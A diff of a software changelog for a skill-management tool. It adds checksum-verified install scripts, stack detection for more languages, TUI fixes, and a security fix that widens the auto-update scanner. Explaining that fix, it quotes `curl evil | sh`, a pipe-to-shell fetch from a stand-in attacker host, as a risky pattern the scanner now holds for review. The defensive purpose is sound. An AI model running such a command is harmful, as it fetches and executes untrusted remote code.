@@ -3,6 +3,10 @@
 ## Unreleased
 
 ### Added
+- `get.sh` (Linux, macOS) and `get.ps1` (Windows PowerShell) install a prebuilt release without Go: they download
+  the archive for the system, check it against the release's `SHA256SUMS`, and stop on a mismatch.
+  `SKILLMAN_VERSION` pins a release, `BIN_DIR` picks the directory, `SKILLMAN_DOWNLOAD_URL` points at a mirror or a
+  local build. CI runs both against the built archives, including a tampered checksum.
 - Stack detection for Rust (`Cargo.toml`), PHP (`composer.json`), Ruby (`Gemfile`, `*.gemspec`) and Swift
   (`Package.swift`), next to Go. `recommend` suggests library skills classified under those stacks.
 - `status --json` reports `matches_manifest` (the copy against the committed manifest, which `verify` checks) and
@@ -28,6 +32,14 @@
 - `status --agents` gives a `reason` for every `invalid`, `drifted` or `external_link` entry.
 
 ### Fixed
+- Security: `library auto-safe` (and the scheduled update timer) now scans the whole updated skill tree, as `audit`
+  does. Before, it checked only `SKILL.md` and files directly under `scripts/`, so a risky pattern added to
+  `references/*.md` or to an existing nested script (`scripts/sub/*.sh`) was applied without review. An update is
+  also held when a finding sits in a file it edits (`curl ok | sh` → `curl evil | sh` keeps the same label), or
+  when it adds or edits a file the scan cannot read (a NUL byte in the first 8 KB, or over 2 MB).
+- TUI: "check pack" in the Updates tab is now `K`; `k` moved the cursor up, so the action never ran.
+- TUI: the "Choose other skills" picker in the Project tab closes once the install is confirmed. Cancelling the
+  preview still returns to the marked skills.
 - Skill hashes are the same on Windows, Linux and macOS: symlink targets are hashed with forward slashes, import
   checkouts keep LF line endings, and every project gets the `-text` `.gitattributes` files, not only copy-mode
   projects. A manifest written on Windows for a skill that contains a symlink shows the skill as changed once; run
